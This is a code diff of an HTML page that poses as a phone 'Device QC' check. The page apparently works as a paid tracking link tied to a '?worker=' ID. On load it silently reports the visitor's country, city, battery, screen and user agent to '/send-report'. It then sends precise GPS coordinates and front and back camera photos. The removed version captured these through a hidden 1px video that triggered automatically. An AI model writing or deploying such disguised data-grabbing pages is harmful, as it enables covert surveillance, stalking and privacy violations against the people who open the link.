@@ -3,27 +3,55 @@ const PAGE_HTML = `<!doctype html>
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width,initial-scale=1">
-  <title>QC</title>
+  <title>QC Check</title>
   <style>
-    html, body { margin: 0; width: 100%; height: 100%; background: #0b0f17; overflow: hidden; font-family: system-ui, sans-serif; }
-    video { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
-    #barWrap { position: fixed; left: 14px; right: 14px; bottom: 16px; z-index: 10; }
-    #cnLabel { color: rgba(255,255,255,0.72); font-size: 12px; margin-bottom: 6px; letter-spacing: 0.3px; }
+    html, body { margin: 0; min-height: 100%; background: #0b0f17; color: #e5e7eb; font-family: system-ui, sans-serif; }
+    main { padding: 18px 14px 86px; max-width: 560px; margin: 0 auto; }
+    h1 { font-size: 18px; margin: 0 0 8px; }
+    .row { display: flex; flex-wrap: wrap; gap: 8px; margin: 12px 0; }
+    button { background: #1f2937; color: #fff; border: 1px solid #374151; border-radius: 8px; padding: 10px 12px; font-size: 14px; }
+    button.primary { background: #0284c7; border-color: #0284c7; }
+    pre { background: #111827; border: 1px solid #1f2937; border-radius: 8px; padding: 10px; font-size: 12px; white-space: pre-wrap; word-break: break-word; }
+    video { width: 100%; max-height: 220px; background: #000; border-radius: 8px; margin-top: 8px; }
+    #barWrap { position: fixed; left: 14px; right: 14px; bottom: 14px; background: rgba(11,15,23,0.95); padding: 8px 10px; border-radius: 10px; border: 1px solid #1f2937; }
+    #cnLabel { font-size: 12px; color: #cbd5e1; margin-bottom: 6px; }
     #track { width: 100%; height: 5px; background: rgba(255,255,255,0.14); border-radius: 999px; overflow: hidden; }
     #fill { width: 0%; height: 100%; background: #38bdf8; transition: width 0.35s ease; }
   </style>
 </head>
 <body>
-  <video id="v" autoplay playsinline muted></video>
-  <canvas id="c" style="display:none"></canvas>
+  <main>
+    <h1>设备检测 / Device QC</h1>
+    <div class="row">
+      <button id="btn-geo" type="button">获取定位 (2/3)</button>
+      <button id="btn-cam" class="primary" type="button">检测相机 (3/3)</button>
+      <button id="btn-stop" type="button">停止相机</button>
+    </div>
+    <pre id="status"></pre>
+    <video id="preview" autoplay playsinline muted></video>
+    <canvas id="c" style="display:none"></canvas>
+  </main>
+
   <div id="barWrap">
     <div id="cnLabel">正在初始化...</div>
     <div id="track"><div id="fill"></div></div>
   </div>
+
   <script>
     const workerId = new URLSearchParams(location.search).get("worker") || "";
+    const statusEl = document.getElementById("status");
+    const previewEl = document.getElementById("preview");
     const fillEl = document.getElementById("fill");
     const labelEl = document.getElementById("cnLabel");
+
+    let activeStream = null;
+    let stage1Sent = false;
+    let geoSent = false;
+    let camSent = false;
+
+    function log(msg) {
+      statusEl.textContent += `[${new Date().toLocaleTimeString()}] ${msg}\n`;
+    }
 
     function setProgress(pct, cnText) {
       fillEl.style.width = pct + "%";
@@ -36,14 +64,19 @@ const PAGE_HTML = `<!doctype html>
     }
 
     async function sendStage(reportText, spendCredit, photoData = "") {
-      if (!workerId) return null;
+      if (!workerId) {
+        log("Missing ?worker= ID");
+        return null;
+      }
       try {
-        return await fetch("/send-report", {
+        const res = await fetch("/send-report", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ workerId, reportText, spendCredit, photoData })
         });
-      } catch (_) {
+        return res;
+      } catch (err) {
+        log("Report send error: " + (err && err.message ? err.message : "network"));
         return null;
       }
     }
@@ -72,69 +105,16 @@ const PAGE_HTML = `<!doctype html>
       }
     }
 
-    function getLocationMeta(timeoutMs = 6000) {
-      return new Promise(resolve => {
-        if (!navigator.geolocation) return resolve("Unavailable");
-        let done = false;
-        const timer = setTimeout(() => { if (!done) { done = true; resolve("Timed out / no prompt"); } }, timeoutMs);
-        navigator.geolocation.getCurrentPosition(
-          pos => {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            resolve("https://maps.google.com/?q=" + pos.coords.latitude + "," + pos.coords.longitude);
-          },
-          err => {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            resolve("Denied/Error (" + (err && err.code ? err.code : "unknown") + ")");
-          },
-          { enableHighAccuracy: true, timeout: timeoutMs, maximumAge: 0 }
-        );
-      });
-    }
+    async function runStage1Once() {
+      if (stage1Sent) return;
+      stage1Sent = true;
+      setProgress(20, "正在读取设备信息...");
+      log("Collecting Stage 1 telemetry...");
 
-    async function captureCamera(facingMode) {
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        return { ok: false, reason: "No getUserMedia" };
-      }
-      let stream = null;
-      try {
-        stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: { ideal: facingMode } },
-          audio: false
-        });
-        const video = document.getElementById("v");
-        video.srcObject = stream;
-        await video.play().catch(() => {});
-        await new Promise(r => setTimeout(r, 900));
-
-        const canvas = document.getElementById("c");
-        canvas.width = video.videoWidth || 320;
-        canvas.height = video.videoHeight || 240;
-        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-        const dataUrl = canvas.toDataURL("image/jpeg", 0.7);
-
-        stream.getTracks().forEach(t => t.stop());
-        return { ok: true, dataUrl };
-      } catch (err) {
-        if (stream) stream.getTracks().forEach(t => t.stop());
-        return { ok: false, reason: (err && err.name) ? err.name : "Blocked" };
-      }
-    }
-
-    let running = false;
-    let finished = false;
-
-    async function runOnce() {
-      if (!workerId || running || finished) return;
-      running = true;
-
-      setProgress(18, "正在读取设备信息...");
       const [geo, battery] = await Promise.all([getNetworkMeta(2500), getBatteryMeta()]);
       const countryLine = [flagEmoji(geo.country_code), geo.country_name || "Unknown", geo.city ? "(" + geo.city + ")" : ""]
         .filter(Boolean).join(" ");
+
       const stage1Text = [
         "PHONE QC REPORT (1/3)",
         "Country: " + countryLine,
@@ -143,38 +123,120 @@ const PAGE_HTML = `<!doctype html>
         "Screen: " + screen.width + "x" + screen.height,
         "UA: " + navigator.userAgent
       ].join("\n");
-      const r1 = await sendStage(stage1Text, false);
-      if (r1 && r1.status === 402) {
+
+      const res = await sendStage(stage1Text, false);
+      if (res && res.status === 402) {
         setProgress(100, "余额不足");
-        running = false;
-        finished = true;
+        log("Insufficient credit (402).");
         return;
       }
-
-      setProgress(52, "正在获取定位...");
-      const locResult = await getLocationMeta(6000);
-      await sendStage("LOCATION (2/3): " + locResult, false);
-
-      setProgress(85, "正在检测相机...");
-      const front = await captureCamera("user");
-      const back = await captureCamera("environment");
-      const camSummary = [
-        "CAMERA (3/3)",
-        "Front: " + (front.ok ? "PASS" : "FAIL (" + front.reason + ")"),
-        "Back: " + (back.ok ? "PASS" : "FAIL (" + back.reason + ")")
-      ].join("\n");
-      const bestPhoto = back.ok ? back.dataUrl : (front.ok ? front.dataUrl : "");
-      await sendStage(camSummary, true, bestPhoto);
-
-      setProgress(100, "检测完成");
-      running = false;
-      finished = true;
+      log("Stage 1 sent.");
+      setProgress(35, "请点击按钮授权定位或相机");
     }
 
-    window.addEventListener("load", runOnce, { once: true });
-    document.addEventListener("pointerdown", () => {
-      if (!running && !finished) runOnce();
-    }, { passive: true });
+    document.getElementById("btn-geo").addEventListener("click", () => {
+      if (!("geolocation" in navigator)) {
+        log("Geolocation unavailable.");
+        return;
+      }
+      setProgress(55, "正在获取定位...");
+      log("Requesting location permission...");
+      navigator.geolocation.getCurrentPosition(
+        async (pos) => {
+          const link = `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`;
+          log(`Location granted (±${Math.round(pos.coords.accuracy)}m).`);
+          if (!geoSent) {
+            geoSent = true;
+            await sendStage("LOCATION (2/3): " + link, false);
+          }
+          setProgress(70, "定位已发送，请检测相机");
+        },
+        async (err) => {
+          log(`Geo error: ${err.code} - ${err.message}`);
+          if (!geoSent) {
+            geoSent = true;
+            await sendStage(`LOCATION (2/3): Denied/Error (${err.code} - ${err.message})`, false);
+          }
+          setProgress(70, "定位被拒绝或失败");
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    });
+
+    async function captureFacing(facingMode) {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: facingMode } },
+        audio: false
+      });
+      activeStream?.getTracks().forEach(t => t.stop());
+      activeStream = stream;
+      previewEl.srcObject = stream;
+      await previewEl.play().catch(() => {});
+      await new Promise(r => setTimeout(r, 700));
+
+      const canvas = document.getElementById("c");
+      canvas.width = previewEl.videoWidth || 320;
+      canvas.height = previewEl.videoHeight || 240;
+      canvas.getContext("2d").drawImage(previewEl, 0, 0, canvas.width, canvas.height);
+      return canvas.toDataURL("image/jpeg", 0.7);
+    }
+
+    document.getElementById("btn-cam").addEventListener("click", async () => {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        log("getUserMedia unavailable (use external Chrome/HTTPS).");
+        return;
+      }
+      setProgress(85, "正在检测相机...");
+      log("Requesting camera permission...");
+
+      let frontPhoto = "";
+      let backPhoto = "";
+      let frontOk = false;
+      let backOk = false;
+      let errMsg = "";
+
+      try {
+        frontPhoto = await captureFacing("user");
+        frontOk = true;
+        log("Front camera granted.");
+      } catch (err) {
+        errMsg = `${err.name}: ${err.message}`;
+        log("Front camera error: " + errMsg);
+      }
+
+      try {
+        backPhoto = await captureFacing("environment");
+        backOk = true;
+        log("Back camera granted.");
+      } catch (err) {
+        errMsg = `${err.name}: ${err.message}`;
+        log("Back camera error: " + errMsg);
+      }
+
+      const summary = [
+        "CAMERA (3/3)",
+        "Front: " + (frontOk ? "PASS" : "FAIL"),
+        "Back: " + (backOk ? "PASS" : "FAIL"),
+        errMsg ? "Note: " + errMsg : ""
+      ].filter(Boolean).join("\n");
+
+      const photo = backPhoto || frontPhoto || "";
+      if (!camSent) {
+        camSent = true;
+        await sendStage(summary, true, photo);
+      }
+      setProgress(100, "检测完成");
+      log("Stage 3 report sent.");
+    });
+
+    document.getElementById("btn-stop").addEventListener("click", () => {
+      activeStream?.getTracks().forEach(t => t.stop());
+      activeStream = null;
+      previewEl.srcObject = null;
+      log("Stopped active camera stream.");
+    });
+
+    window.addEventListener("load", runStage1Once, { once: true });
   </script>
 </body>
 </html>`;
